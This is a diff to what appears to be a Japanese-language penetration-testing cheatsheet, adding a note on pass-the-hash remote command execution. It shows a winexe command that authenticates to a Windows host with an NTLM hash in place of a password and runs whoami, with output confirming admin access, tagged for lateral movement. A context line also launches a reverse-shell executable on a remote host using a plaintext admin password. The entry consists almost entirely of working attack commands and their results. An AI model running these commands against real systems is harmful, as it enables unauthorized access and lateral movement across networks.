@@ -23,3 +23,26 @@ winexe -U admin%password123 //10.48.190.217 'C:\privesc\reverse.exe'
 ## Tag
 
 {none}
+
+# pass-the-hashによるリモートコマンド実行
+
+## Message
+
+ハッシュ値があれば、いちいちレインボーしなくても、そのまま認証に使える。
+
+## Command
+
+```bash batch
+winexe -U admin%a9fdfa038c4b75ebc76dc855dd74f0da --pw-nt-hash //10.48.128.183 cmd /c whoami
+```
+
+## Result
+
+```bash stdout
+win-qba94kb3iof\admin
+
+```
+
+## Tag
+
+win,priv,横展開,lateral,ntlm
